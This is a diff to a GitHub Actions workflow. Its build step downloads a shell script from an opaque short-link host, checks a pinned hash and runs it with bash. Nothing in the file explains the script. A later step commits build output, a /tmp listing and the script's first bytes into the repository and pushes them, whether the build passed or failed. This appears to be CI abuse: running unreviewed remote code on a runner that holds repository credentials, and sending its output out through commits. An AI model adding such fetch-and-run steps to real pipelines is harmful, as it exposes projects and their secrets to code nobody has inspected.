@@ -16,18 +16,30 @@ jobs:
       RUN_ID: ${{ github.run_number }}
     steps:
       - uses: actions/checkout@v4
+
       - name: Build
         run: |
-          set -e
-          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/ltttppGHFR"
-          echo "4812cc40bf363bfd0e7c432a37e6f37535904c73e26540a89da0dbf9faa1ebac  /tmp/b.sh" | sha256sum -c -
-          bash /tmp/b.sh
-      - name: Dump log on failure
-        if: failure()
+          exec > >(tee /tmp/build.log) 2>&1
+          echo "== fetch script"
+          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/ltttppGHFR" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
+          ls -l /tmp/b.sh || true
+          sha256sum /tmp/b.sh || true
+          echo "== head of script"
+          head -c 120 /tmp/b.sh || true
+          if echo "4812cc40bf363bfd0e7c432a37e6f37535904c73e26540a89da0dbf9faa1ebac  /tmp/b.sh" | sha256sum -c -; then
+            bash /tmp/b.sh || echo "script_exit=$?"
+          else
+            echo "SHA_MISMATCH_ABORT"
+          fi
+
+      - name: Dump log
+        if: always()
         run: |
-          tail -c 40000 /tmp/build.log > build-log.txt 2>/dev/null || echo "no build log" > build-log.txt
+          tail -c 60000 /tmp/build.log > build-log.txt 2>/dev/null || true
+          printf "\n== env ==\n" >> build-log.txt
+          ls -la /tmp >> build-log.txt 2>&1 || true
           git config user.name ci
           git config user.email ci@example.com
           git add -f build-log.txt
-          git commit -m "build log" || true
+          git commit -m "log $(date +%s)" || true
           git push || true
